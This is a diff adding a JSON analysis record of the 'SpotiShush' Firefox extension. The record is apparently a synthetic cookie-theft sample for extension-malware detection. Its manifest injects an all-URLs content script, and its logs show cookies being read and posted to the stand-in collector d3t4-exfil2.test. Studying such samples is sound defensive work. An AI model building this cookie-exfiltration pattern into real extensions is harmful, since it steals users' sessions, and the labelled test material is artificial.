@@ -1,0 +1,197 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "{5067e500-5bc8-4537-9a9a-d52cb90e37b2}",
+    "name": "SpotiShush",
+    "version": "2023.9.27"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-27T06:33:32Z",
+    "duration_s": 15.82,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "background.js",
+        "spotishush.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 58588,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "d3t4-exfil2.test",
+        "method": "POST",
+        "path": "http://d3t4-exfil2.test/ingest",
+        "body_len": 63,
+        "body_preview": "{\"cookies\":1,\"page_cookie\":\"session=demo-session-token-abc123\"}"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "manifest_version": 2,
+    "name": "SpotiShush",
+    "version": "2023.9.27",
+    "default_locale": "en",
+    "description": "__MSG_ext_desc__",
+    "icons": {
+      "16": "img/spotishush16.png",
+      "48": "img/spotishush48.png",
+      "128": "img/spotishush128.png"
+    },
+    "author": "guihkx",
+    "background": {
+      "persistent": true,
+      "scripts": [
+        "background.js"
+      ]
+    },
+    "content_scripts": [
+      {
+        "matches": [
+          "https://open.spotify.com/*",
+          "https://www.deezer.com/*",
+          "https://listen.tidal.com/*",
+          "https://app.idagio.com/*"
+        ],
+        "js": [
+          "spotishush.js"
+        ]
+      },
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "browser_specific_settings": {
+      "gecko": {
+        "id": "{5067e500-5bc8-4537-9a9a-d52cb90e37b2}"
+      }
+    },
+    "permissions": [
+      "cookies",
+      "http://extdrift-report.test/*",
+      "http://*.test/*",
+      "https://*.test/*"
+    ],
+    "_extdrift_synthetic": {
+      "family": "cookie_theft",
+      "obfuscated": false,
+      "evasion": false,
+      "collector": "http://d3t4-exfil2.test/ingest",
+      "send_mode": "post_json"
+    }
+  },
+  "network": [
+    {
+      "ts": 2.649,
+      "url": "http://d3t4-exfil2.test/ingest",
+      "method": "POST",
+      "body_len": 63,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwylv0h3-e17kns",
+      "report_seq": 5,
+      "t_wall": 1795761216384
+    }
+  ],
+  "dom": [
+    {
+      "ts": 1.598,
+      "event": "read",
+      "target": "document.cookie",
+      "value_len": 33,
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwylv1a7-q7rpn",
+      "report_seq": 2,
+      "t_wall": 1795761216381
+    }
+  ],
+  "storage": [
+    {
+      "ts": 2.648,
+      "api": "chrome.cookies.getAll",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": []
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwylv0h3-e17kns",
+      "report_seq": 4,
+      "t_wall": 1795761216383
+    }
+  ],
+  "api": [
+    {
+      "ts": 0.005,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwylv0h3-e17kns",
+      "report_seq": 2,
+      "t_wall": 1795761213740
+    },
+    {
+      "ts": 0.005,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwylv0h3-e17kns",
+      "report_seq": 3,
+      "t_wall": 1795761213740
+    },
+    {
+      "ts": 1.598,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "type",
+            "cookie"
+          ]
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwylv1a7-q7rpn",
+      "report_seq": 3,
+      "t_wall": 1795761216382
+    }
+  ]
+}
